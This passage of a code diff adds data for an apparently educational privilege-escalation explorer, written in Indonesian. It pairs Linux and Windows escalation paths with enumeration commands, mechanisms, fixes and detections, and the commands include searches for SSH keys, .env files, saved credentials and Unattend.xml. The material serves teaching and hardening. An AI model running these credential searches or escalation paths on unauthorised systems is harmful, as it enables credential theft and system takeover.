+        det:'Drift check berkala hasil getcap dibandingkan baseline CIS di pipeline IaC.'
+      },
+      {
+        id:'lx4', title:'Cron Jobs & Systemd Timers Writable', risk:'Tinggi',
+        cmd:'ls -la /etc/cron* && systemctl list-timers --all',
+        mech:'Skrip perawatan yang dijadwalkan root tetapi dapat ditulis user/grup biasa — atau wildcard PATH di crontab — memungkinkan injeksi perintah terjadwal sebagai root.',
+        fix:'Kunci kepemilikan root:root (chmod 700/750) untuk seluruh skrip cron beserta folder induknya, serta nyatakan PATH ketat di bagian atas crontab.',
+        det:'FIM (Wazuh/AIDE) pada /etc/cron*, /var/spool/cron, dan folder skrip /opt/.'
+      },
+      {
+        id:'lx5', title:'Writable PATH / Systemd Unit Files', risk:'Kritis',
+        cmd:'find /etc/systemd/system -writable -type f 2>/dev/null',
+        mech:'Jika file unit .service milik layanan root dapat diedit user biasa (ExecStart=), restart atau daemon-reload berikutnya langsung mengeksekusi payload sebagai root.',
+        fix:'Pastikan seluruh unit systemd dimiliki root:root dengan mode 644 (direktori 755) dan terapkan hardening directive (NoNewPrivileges=true, ProtectSystem=strict).',
+        det:'auditd & Wazuh FIM memantau event write/chmod di /etc/systemd/system/.'
+      },
+      {
+        id:'lx6', title:'NFS Share no_root_squash', risk:'Tinggi',
+        cmd:'cat /etc/exports 2>/dev/null   # periksa no_root_squash',
+        mech:'Secara default NFS memetakan root klien ke nobody (root_squash). Jika no_root_squash aktif dan penyerang memiliki root pada mesin lain di LAN, ia dapat menulis biner SUID root ke share yang ter-mount.',
+        fix:'Selalu pakai root_squash (default aman), batasi subnet IP spesifik, aktifkan NFSv4 + Kerberos (sec=krb5p), dan mount dengan nosuid di klien.',
+        det:'Audit konfigurasi /etc/exports & alert jika muncul file mode 4755 di mount NFS.'
+      },
+      {
+        id:'lx7', title:'Docker Socket / Group Container Escape', risk:'Kritis',
+        cmd:'id && ls -la /var/run/docker.sock 2>/dev/null',
+        mech:'Akses ke grup docker atau /var/run/docker.sock memungkinkan user meluncurkan container dengan bind-mount host root filesystem (/) sehingga memperoleh kendali penuh atas host!',
+        fix:'Perlakukan grup docker setara root! Gunakan rootless Docker/Podman, batasi akses socket, dan blokir --privileged serta hostPath mount di Kubernetes.',
+        det:'Audit keanggotaan grup docker/lxd & deteksi mount "/" di audit log Docker daemon.'
+      },
+      {
+        id:'lx8', title:'Secrets Bocor & Kernel CVE Backport Triage', risk:'Sedang',
+        cmd:'uname -r && ls -la ~/.ssh /var/www/*/.env 2>/dev/null',
+        mech:'Kredensial hardcoded di .env world-readable, riwayat shell, atau backup sering langsung memberi akses ke akun sudo/DB — jauh lebih aman diverifikasi daripada kernel exploit yang berisiko panic.',
+        fix:'Pindahkan secret ke Vault, set chmod 600 pada file sensitif, dan terapkan patch kernel terjadwal (verifikasi changelog backport distro!).',
+        det:'Secret scanning pada CI/CD dan baseline patch management berbasis CVSS + KEV.'
+      }
+    ]
+  });
+
+  createPrivEscExplorer({
+    filterId:'rt4_win_filters', listId:'rt4_win_list', detailId:'rt4_win_detail',
+    meterId:'rt4_win_meter', scoreId:'rt4_win_score',
+    items:[
+      {
+        id:'w1', title:'Token Impersonation (SeImpersonatePrivilege)', risk:'Kritis',
+        cmd:'whoami /priv',
+        mech:'Akun layanan IIS/MSSQL sering memegang SeImpersonatePrivilege atau SeAssignPrimaryTokenPrivilege. Melalui trik DCOM/named-pipe coercion di lab (kelas PrintSpoofer/Potato), token SYSTEM dapat ditiru.',
+        fix:'Jalankan aplikasi dengan Virtual Account/gMSA berhak minimum, tinjau Local Security Policy User Rights Assignment, dan terapkan cumulative update Windows terbaru.',
+        det:'Sysmon ID 1: proses cmd.exe/powershell.exe lahir dari parent w3wp.exe atau sqlservr.exe.'
+      },
+      {
+        id:'w2', title:'Unquoted Service Path + Writable Parent', risk:'Tinggi',
+        cmd:'Get-CimInstance Win32_Service | ? {$_.PathName -notmatch \'^"\' -and $_.PathName -match \' \' -and $_.PathName -notmatch \'Windows\'}',
+        mech:'Path dengan spasi tanpa tanda kutip memaksa Windows mencoba mengeksekusi C:\\Program.exe dan prefix folder lain lebih dulu. Butuh kombinasi: path tidak dikutip DAN folder induk dapat ditulis user.',
+        fix:'Bungkus ImagePath di HKLM\\SYSTEM\\CurrentControlSet\\Services\\<Svc> dengan tanda kutip ganda serta kunci ACL folder agar hanya Administrators/SYSTEM yang dapat menulis.',
+        det:'Sysmon ID 1 / EDR: eksekusi executable asing di C:\\ atau C:\\Program Files\\.'
+      },
+      {
+        id:'w3', title:'Weak Service Binary & Registry ACL', risk:'Kritis',
+        cmd:'icacls "C:\\Program Files\\CorpApp\\svc.exe" && Get-Acl "HKLM:\\SYSTEM\\CurrentControlSet\\Services\\CorpApp"',
+        mech:'Izin Modify/FullControl untuk Users/Authenticated Users pada executable layanan atau kunci Registry ImagePath memungkinkan penggantian biner yang dieksekusi sebagai SYSTEM saat layanan dimulai ulang.',
+        fix:'Cabut izin tulis non-admin pada seluruh binary layanan dan Registry Services via GPO/icacls; audit perangkat lunak vendor pihak ketiga sebelum rilis produksi.',
+        det:'Event 4663 (file/registry write) & Sysmon ID 12/13 pada kunci Services.'
+      },
+      {
+        id:'w4', title:'AlwaysInstallElevated (GPO HKLM + HKCU)', risk:'Tinggi',
+        cmd:'reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated',
+        mech:'Bila nilai HKLM dan HKCU keduanya 1, installer .msi apa pun yang dijalankan user biasa akan dieksekusi penuh dengan hak NT AUTHORITY\\SYSTEM.',
+        fix:'Setel AlwaysInstallElevated = 0 (Disabled) di HKLM maupun HKCU melalui Group Policy dan terapkan AppLocker/WDAC pada folder %TEMP% dan Downloads.',
+        det:'GPO compliance check & Sysmon ID 1 pada msiexec.exe dari path user-writable.'
+      },
+      {
+        id:'w5', title:'Scheduled Tasks & Startup Folder Hijack', risk:'Tinggi',
+        cmd:'Get-ScheduledTask | ? {$_.TaskPath -notlike "\\Microsoft*"} | Select TaskName,Actions',
+        mech:'Task yang dijalankan SYSTEM atau akun admin tetapi memanggil skrip .ps1/.bat di folder writable memberi jalur persistensi dan eskalasi langsung saat jadwal berjalan.',
+        fix:'Simpan seluruh skrip task di lokasi terproteksi admin (mis. C:\\Program Files\\Ops\\) dengan ACL ketat dan tandatangani skrip PowerShell (AllSigned).',
+        det:'Windows Security Event 4698 (Task created) & 4702 (Task updated) serta FIM folder skrip.'
+      },
+      {
+        id:'w6', title:'Credential Manager, DPAPI & Sisa Config', risk:'Sedang',
+        cmd:'cmdkey /list && Get-ChildItem C:\\ -Include Unattend.xml,web.config -Recurse -EA 0',
+        mech:'Password yang disimpan di Credential Manager (runas /savecred), sisa file provisioning Unattend.xml, web.config, atau ConsoleHost_history.txt sering dieksploitasi tanpa exploit biner.',
+        fix:'Hapus Unattend.xml setelah imaging, gunakan Windows LAPS untuk admin lokal, migrasi rahasia aplikasi ke secret vault/managed identity, dan lindungi kunci master DPAPI.',
+        det:'Event 4663 pada akses file provisioning & larangan password plaintext dalam repositori skrip.'
+      },
+      {
+        id:'w7', title:'DLL Search Order Hijacking & PATH Abuse', risk:'Tinggi',
+        cmd:'$env:PATH -split ";" | % { icacls $_ 2>$null }',
+        mech:'Aplikasi atau service SYSTEM yang mencoba memuat DLL opsional yang hilang akan mencarinya di folder aplikasi maupun direktori %PATH%. Jika user dapat menulis di sana, DLL jahat akan termuat sebagai SYSTEM.',
+        fix:'Aktifkan SafeDllSearchMode=1, gunakan LoadLibraryEx dengan flag path sistem yang eksplisit, dan pastikan tidak ada folder writable oleh user di system PATH.',
+        det:'Sysmon ID 7 (ImageLoaded) untuk DLL tanpa tanda tangan valid di path tak lazim.'
+      },
+      {
+        id:'w8', title:'SeBackupPrivilege / SeRestorePrivilege Abuse', risk:'Kritis',
+        cmd:'whoami /priv | findstr /i "Backup Restore Ownership"',
+        mech:'Akun operator backup dapat melewati ACL NTFS untuk menyalin hive Registry SAM/SYSTEM atau database NTDS.dit (via Volume Shadow Copy), membuka jalan ke hash admin lokal/domain.',
+        fix:'Batasi grup Backup Operators hanya ke akun Tier 0/jump host khusus dengan MFA dan pemantauan ketat; audit delegasi privilese setiap kuartal.',
+        det:'Event 4672 (special privileges assigned) & 4663 akses hive SAM/SECURITY.'
+      }
+    ]
+  });
+})();
+</script>
